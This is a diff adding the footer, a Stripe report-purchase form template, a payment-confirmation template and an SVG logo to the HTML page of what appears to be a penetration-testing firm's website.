+            <li><a href="/about.html">About</a></li>
+            <li><a href="/careers.html">Careers</a></li>
+          </ul>
+        </nav>
+        <nav aria-label="Get in touch">
+          <h2>Get in touch</h2>
+          <ul>
+            <li><a href="/request.html">Ask about a test</a></li>
+            <li><a href="/updates.html">Get updates by email</a></li>
+            <li><a href="/contact.html">Contact</a></li>
+            <li><a href="https://tomgriffin.netlify.app" target="_blank" rel="noopener">Tom&rsquo;s portfolio</a></li>
+            <li><a href="https://www.youtube.com/@R3Secur1ty" target="_blank" rel="noopener">YouTube</a></li>
+          </ul>
+        </nav>
+      </div>
+      <p class="legal small muted">&copy; 2026 R3Security LLC. All rights reserved.<span class="dot"> &middot; </span><a href="/privacy.html">Privacy</a> &middot; <a href="/terms.html">Terms</a></p>
+    </div>
+  </footer>
+  <!-- /part: foot -->
+  <!-- part: buy -->
+  <!-- The pay form. js/pay.js puts it in the window of the report that is bought. -->
+  <template id="pay-form">
+    <div class="buy-form">
+      <p class="buy-price"><b data-price></b> <span>One payment. The file is yours to keep.</span></p>
+      <p>Sign up for a penetration test within 30 days of buying, and the <span data-price></span> comes off its price.</p>
+      <form novalidate>
+        <div class="field">
+          <label for="buy-email">Your email</label>
+          <span class="hint" id="buy-email-hint">Stripe sends the receipt here.</span>
+          <input type="email" id="buy-email" autocomplete="email" maxlength="254" aria-describedby="buy-email-hint">
+        </div>
+        <p class="buy-where"><b>United States only for now.</b> Your card&rsquo;s billing address must be there.</p>
+        <div class="buy-card"></div>
+        <p class="buy-say" role="alert"></p>
+        <p class="actions"><button class="btn btn-ink" type="submit"></button></p>
+        <p class="small muted">Stripe takes the payment. Your card number goes to Stripe and never to me. <a href="/privacy.html#buying" target="_blank" rel="noopener">What Stripe gets, and what I keep</a>. <a href="/terms.html#buying" target="_blank" rel="noopener">Buying a report</a>.</p>
+      </form>
+    </div>
+  </template>
+  <template id="pay-done">
+    <div class="buy-done">
+      <h3 tabindex="-1">Paid. Thank you.</h3>
+      <p data-offer>Sign up for a penetration test by <b data-until></b>, and the <span data-price></span> comes off its price. <a href="/request.html" target="_blank" rel="noopener">Ask about a test</a></p>
+      <p class="actions"><button class="btn btn-ink" type="button">Download the PDF</button></p>
+      <p class="buy-say" role="alert"></p>
+      <p class="small muted">Save the file now: this button is here until you close this tab. Lost it later? <a href="/contact.html" target="_blank" rel="noopener">Write to me</a> from the email address on the receipt, and I send it again.</p>
+    </div>
+  </template>
+  <!-- /part: buy -->
+  <!-- part: mark -->
+  <template data-window-mark><svg class="depth" viewBox="0 0 44 44" aria-hidden="true" focusable="false"><path class="floor" d="M22 27l15 5-15 5-15-5z"/><path class="way way-3" d="M13 19v13l6 1"/><path class="shop" d="M19 27h8v6h-8z"/><path class="floor" d="M22 16l16 5-16 5-16-5z"/><path class="way way-2" d="M30 10v11l-17-1"/><path class="floor" d="M22 4l18 6-18 6-18-6z"/><path class="way" d="M44 8l-14 2"/></svg></template>
+  <!-- /part: mark -->
+</body>
+</html>
